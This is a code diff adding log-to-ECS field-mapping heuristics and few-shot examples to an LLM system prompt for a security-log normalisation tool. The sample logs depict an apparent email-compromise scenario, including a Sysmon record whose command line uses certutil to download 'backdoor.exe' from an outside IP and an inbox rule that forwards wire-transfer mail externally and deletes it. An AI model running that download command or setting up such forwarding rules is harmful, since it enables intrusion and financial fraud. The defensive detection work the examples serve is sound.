@@ -246,6 +246,191 @@ SYSTEM_PROMPT = dedent(
     - Do NOT map "DELETED", "ALLOW", "BLOCK", "CreateAccessKey", or similar raw action strings to event.type.
     - Do NOT extract requestParameters.userName to user.name. requestParameters describes the TARGET of the action, not the actor. Use user.target.name instead.
     - Do NOT confuse the acting user (from userIdentity, actor, caller) with the target entity (from requestParameters, targetResource). They map to different ECS field sets: user.* for actor, user.target.* for target.
+
+    Additional source-specific heuristics for this repository:
+    - Azure AD / O365 sign-in logs:
+      - timestamp / CreationTime -> @timestamp
+      - OperationName / Operation -> event.action
+      - UserPrincipalName / UserId / User (scalar string) -> user.name (if plain username) or user.email (if contains @)
+      - IpAddress / ClientIP / src_ip -> source.ip
+      - Location -> labels.location
+      - RiskState / RiskLevel / RiskEventTypes -> labels.risk_* (store as-is, not ECS risk fields)
+      - ClientAppUsed -> labels.client_app
+      - source (azure_ad, office365, sharepoint) -> event.provider
+    - O365 MailItemsAccessed / Send:
+      - Operation -> event.action
+      - UserId -> user.email (contains @)
+      - ClientIP -> source.ip
+      - Recipients (array) -> destination.email (if recipients are email targets)
+    - O365 New-InboxRule:
+      - Operation -> event.action
+      - UserId -> user.email
+      - ClientIP -> source.ip
+      - Parameters.Name -> rule.name
+      - Parameters.ForwardTo / MoveToFolder / DeleteMessage -> custom.inbox_rule.*
+    - SharePoint FileDownloaded:
+      - Operation -> event.action
+      - UserId -> user.email
+      - ClientIP -> source.ip
+      - SourceRelativeUrl -> custom.sharepoint.url
+    - Windows Security EventID 4624 (successful logon):
+      - EventID -> event.code
+      - user (scalar string, no @) -> user.name
+      - logon_type -> labels.logon_type
+      - src_ip -> source.ip
+      - timestamp -> @timestamp
+    - Windows Security EventID 4625 (failed logon):
+      - EventID -> event.code
+      - user -> user.name
+      - logon_type -> labels.logon_type
+      - SubStatus -> error.code
+      - src_ip -> source.ip
+    - Sysmon EventID 1 (process creation):
+      - EventID -> event.code
+      - Image (executable path) -> process.name
+      - CommandLine -> process.command_line
+      - User (DOMAIN\\username format) -> user.name
+
+    Example 5 - Azure AD Sign-in:
+    Input keys:
+    {
+      "log_id": "LOG001",
+      "timestamp": "2026-03-27T10:52:10Z",
+      "source": "azure_ad",
+      "OperationName": "Sign-in activity",
+      "UserPrincipalName": "finance_mgr@bank.local",
+      "IpAddress": "10.0.20.15",
+      "Location": "Pune, IN",
+      "RiskState": "none",
+      "ClientAppUsed": "Outlook"
+    }
+    Output:
+    {
+      "log_id": "labels.log_id",
+      "timestamp": "@timestamp",
+      "source": "event.provider",
+      "OperationName": "event.action",
+      "UserPrincipalName": "user.email",
+      "IpAddress": "source.ip",
+      "Location": "labels.location",
+      "RiskState": "labels.risk_state",
+      "ClientAppUsed": "labels.client_app"
+    }
+
+    Example 6 - Office365 MailItemsAccessed:
+    Input keys:
+    {
+      "log_id": "LOG002",
+      "timestamp": "2026-03-27T10:55:00Z",
+      "source": "office365",
+      "Operation": "MailItemsAccessed",
+      "UserId": "finance_mgr@bank.local",
+      "ClientIP": "10.0.20.15"
+    }
+    Output:
+    {
+      "log_id": "labels.log_id",
+      "timestamp": "@timestamp",
+      "source": "event.provider",
+      "Operation": "event.action",
+      "UserId": "user.email",
+      "ClientIP": "source.ip"
+    }
+
+    Example 7 - Windows Security EventID 4625 (failed logon):
+    Input keys:
+    {
+      "log_id": "LOG001",
+      "timestamp": "2026-03-27T11:00:05Z",
+      "source": "windows_security",
+      "EventID": 4625,
+      "user": "asmith",
+      "logon_type": 3,
+      "src_ip": "203.0.113.45",
+      "SubStatus": "0xC000006A"
+    }
+    Output:
+    {
+      "log_id": "labels.log_id",
+      "timestamp": "@timestamp",
+      "source": "event.provider",
+      "EventID": "event.code",
+      "user": "user.name",
+      "logon_type": "labels.logon_type",
+      "src_ip": "source.ip",
+      "SubStatus": "error.code"
+    }
+
+    Example 8 - Sysmon EventID 1 (process creation):
+    Input keys:
+    {
+      "log_id": "LOG013",
+      "timestamp": "2026-03-27T12:05:00Z",
+      "source": "sysmon",
+      "EventID": 1,
+      "Image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+      "CommandLine": "cmd.exe /c certutil.exe -urlcache -split -f <http://203.0.113.45/backdoor.exe> C:\\\\Temp\\\\backdoor.exe",
+      "User": "BANKLOCAL\\\\tflenderson"
+    }
+    Output:
+    {
+      "log_id": "labels.log_id",
+      "timestamp": "@timestamp",
+      "source": "event.provider",
+      "EventID": "event.code",
+      "Image": "process.name",
+      "CommandLine": "process.command_line",
+      "User": "user.name"
+    }
+
+    Example 9 - O365 New-InboxRule:
+    Input keys:
+    {
+      "log_id": "LOG005",
+      "timestamp": "2026-03-27T11:05:00Z",
+      "source": "office365",
+      "Operation": "New-InboxRule",
+      "UserId": "finance_mgr@bank.local",
+      "ClientIP": "193.168.0.50",
+      "Parameters": {
+        "Name": "Standard Processing",
+        "ForwardTo": "external.audit.finance@gmail.com",
+        "SubjectContainsWords": ["invoice", "wire transfer"],
+        "DeleteMessage": true
+      }
+    }
+    Output:
+    {
+      "log_id": "labels.log_id",
+      "timestamp": "@timestamp",
+      "source": "event.provider",
+      "Operation": "event.action",
+      "UserId": "user.email",
+      "ClientIP": "source.ip",
+      "Parameters": {"_self": "custom.inbox_rule", "_extract": {"Name": "rule.name", "ForwardTo": "destination.email"}}
+    }
+
+    Example 10 - SharePoint FileDownloaded:
+    Input keys:
+    {
+      "log_id": "LOG008",
+      "timestamp": "2026-03-27T11:15:00Z",
+      "source": "sharepoint",
+      "Operation": "FileDownloaded",
+      "UserId": "finance_mgr@bank.local",
+      "ClientIP": "193.168.0.50",
+      "SourceRelativeUrl": "Shared Documents/Finance/Wire_Transfer_Approval_Protocols.pdf"
+    }
+    Output:
+    {
+      "log_id": "labels.log_id",
+      "timestamp": "@timestamp",
+      "source": "event.provider",
+      "Operation": "event.action",
+      "UserId": "user.email",
+      "ClientIP": "source.ip",
+      "SourceRelativeUrl": "custom.sharepoint.url"
+    }
     """
 ).strip()
 
